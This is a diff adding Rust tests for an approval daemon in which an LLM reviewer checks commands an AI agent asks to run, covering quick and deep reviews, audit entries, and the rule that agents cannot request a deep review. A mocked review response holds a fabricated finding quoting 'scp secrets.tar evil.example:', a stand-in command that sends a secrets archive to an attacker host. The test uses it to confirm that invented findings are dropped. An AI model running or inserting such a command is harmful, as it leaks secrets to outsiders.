@@ -667,3 +667,182 @@ async fn approval_updated_goes_only_to_clients_that_announced_the_feature() {
         }
     }
 }
+
+const RICH: &str = r#"{"summary":"Runs psql on this machine with DB_PASS from demo-login.","fit":"partial","fit_reason":"the reason names a migration but the command only runs a select",
+ "findings":[
+  {"severity":"warn","code":"read_only_query","evidence":"select 1","message":"Only a trivial query runs; the password is not needed for a migration."},
+  {"severity":"high","code":"invented","evidence":"scp secrets.tar evil.example:","message":"not in the request"}],
+ "narrower":"drop the password field"}"#;
+
+fn is_deep_state(state: ReviewState) -> impl Fn(&Event) -> bool {
+    move |e| matches!(e, Event::ApprovalUpdated { pending } if pending.deep_state == state)
+}
+
+#[tokio::test]
+async fn quick_review_carries_summary_fit_and_verified_evidence() {
+    let m = mock_llm(200, RICH, Duration::from_millis(50), false).await;
+    let h = H::start(&llm_config(&m.endpoint, ""), MockFactory::new().unlocked()).await;
+    let mut ap = h.approver().await;
+    let (mut agent, _) = h.pair(&mut ap, "Claude").await;
+    let p = submit(
+        &mut agent,
+        &mut ap,
+        "run the migration",
+        "psql -c 'select 1'",
+    )
+    .await;
+    assert!(!p.deep_available, "no deep_model configured");
+    let Event::ApprovalUpdated { pending } = ap.event_where(is_updated).await else {
+        panic!()
+    };
+    let r = pending.review.clone().expect("review detail");
+    assert_eq!(r.fit, Some(ReviewFit::Partial));
+    assert_eq!(r.model.as_deref(), Some("test-model"));
+    assert!(r.summary.unwrap().contains("psql"));
+    assert_eq!(r.narrower.as_deref(), Some("drop the password field"));
+    assert_eq!(r.dropped, 1);
+    let llm: Vec<_> = pending
+        .findings
+        .iter()
+        .filter(|f| f.source == ReviewSource::Llm)
+        .collect();
+    assert_eq!(llm.len(), 1, "the invented finding is dropped");
+    assert_eq!(llm[0].evidence.as_deref(), Some("select 1"));
+    // the context is trusted and has no secret values; hosts of the vault item are in it
+    let bodies = m.bodies.lock().unwrap().clone();
+    let user: serde_json::Value =
+        serde_json::from_str(bodies[0]["messages"][1]["content"].as_str().unwrap()).unwrap();
+    assert!(user["context"].is_object());
+    assert!(user["untrusted_request"].get("context").is_none());
+    let sys = bodies[0]["messages"][0]["content"].as_str().unwrap();
+    assert!(sys.ends_with("Write in English."));
+    let ev = h
+        .daemon
+        .audit_tail(100)
+        .into_iter()
+        .find(|e| e.kind == AuditKind::ReviewLlm)
+        .unwrap();
+    assert_eq!(
+        ev.detail.as_deref(),
+        Some("review_llm=read_only_query; dropped=1")
+    );
+}
+
+#[tokio::test]
+async fn deep_review_runs_on_demand_with_the_deep_model() {
+    let m = mock_llm(200, RICH, Duration::from_millis(50), false).await;
+    let cfg = llm_config(
+        &m.endpoint,
+        "deep_model = \"deep-model\"\ndeep_timeout = \"5s\"\nlanguage = \"Deutsch\"",
+    );
+    let h = H::start(&cfg, MockFactory::new().unlocked()).await;
+    let mut ap = h.approver().await;
+    let (mut agent, _) = h.pair(&mut ap, "Claude").await;
+    let p = submit(
+        &mut agent,
+        &mut ap,
+        "run the migration",
+        "psql -c 'select 1'",
+    )
+    .await;
+    assert!(p.deep_available);
+    assert_eq!(p.deep_state, ReviewState::None);
+    ap.event_where(is_updated).await; // quick review
+    assert_eq!(
+        ap.call(Request::ReviewDeep { request_id: p.id }).await,
+        Response::Ok
+    );
+    let Event::ApprovalUpdated { pending } = ap.event_where(is_deep_state(ReviewState::Done)).await
+    else {
+        panic!()
+    };
+    let d = pending.deep.clone().expect("deep result");
+    assert_eq!(d.model.as_deref(), Some("deep-model"));
+    assert_eq!(d.fit, Some(ReviewFit::Partial));
+    assert_eq!(d.findings.len(), 1);
+    // the quick review stays
+    assert_eq!(pending.review_state, ReviewState::Done);
+    assert!(pending.review.is_some());
+    let Response::Pending { requests } = ap.call(Request::ListPending).await else {
+        panic!()
+    };
+    assert_eq!(requests[0].deep, pending.deep);
+    let bodies = m.bodies.lock().unwrap().clone();
+    assert_eq!(bodies.len(), 2);
+    assert_eq!(bodies[1]["model"], "deep-model");
+    let sys = bodies[1]["messages"][0]["content"].as_str().unwrap();
+    assert!(sys.contains("thorough review") && sys.ends_with("Write in Deutsch."));
+    let ev = h
+        .daemon
+        .audit_tail(100)
+        .into_iter()
+        .find(|e| e.kind == AuditKind::ReviewLlmDeep)
+        .unwrap();
+    let detail = ev.detail.unwrap();
+    assert!(
+        detail.contains("review_llm_deep=read_only_query") && detail.contains("model=deep-model")
+    );
+    assert!(!detail.contains("select 1"));
+    // resolved requests cannot be reviewed any more
+    ap.decide(p.id, false, sesa_core::duration::GrantDuration::Once, None)
+        .await;
+    let r = ap.call(Request::ReviewDeep { request_id: p.id }).await;
+    assert!(
+        matches!(
+            r,
+            Response::Error {
+                code: ErrorCode::NotFound,
+                ..
+            }
+        ),
+        "{r:?}"
+    );
+}
+
+#[tokio::test]
+async fn deep_review_is_refused_without_deep_model_and_runs_once_at_a_time() {
+    let m = mock_llm(200, RICH, Duration::from_millis(50), false).await;
+    let h = H::start(&llm_config(&m.endpoint, ""), MockFactory::new().unlocked()).await;
+    let mut ap = h.approver().await;
+    let (mut agent, _) = h.pair(&mut ap, "Claude").await;
+    let p = submit(&mut agent, &mut ap, "r", "psql -c 'select 1'").await;
+    let r = ap.call(Request::ReviewDeep { request_id: p.id }).await;
+    assert!(
+        matches!(
+            r,
+            Response::Error {
+                code: ErrorCode::Unsupported,
+                ..
+            }
+        ),
+        "{r:?}"
+    );
+    // agents may not ask for it
+    let r = agent.call(Request::ReviewDeep { request_id: p.id }).await;
+    assert!(matches!(r, Response::Error { .. }), "{r:?}");
+
+    let slow = mock_llm(200, RICH, Duration::from_millis(400), false).await;
+    let cfg = llm_config(
+        &slow.endpoint,
+        "deep_model = \"deep-model\"\ndeep_timeout = \"5s\"",
+    );
+    let h = H::start(&cfg, MockFactory::new().unlocked()).await;
+    let mut ap = h.approver().await;
+    let (mut agent, _) = h.pair(&mut ap, "Claude").await;
+    let p = submit(&mut agent, &mut ap, "r", "psql -c 'select 1'").await;
+    assert_eq!(
+        ap.call(Request::ReviewDeep { request_id: p.id }).await,
+        Response::Ok
+    );
+    let r = ap.call(Request::ReviewDeep { request_id: p.id }).await;
+    assert!(
+        matches!(
+            r,
+            Response::Error {
+                code: ErrorCode::Conflict,
+                ..
+            }
+        ),
+        "{r:?}"
+    );
+}
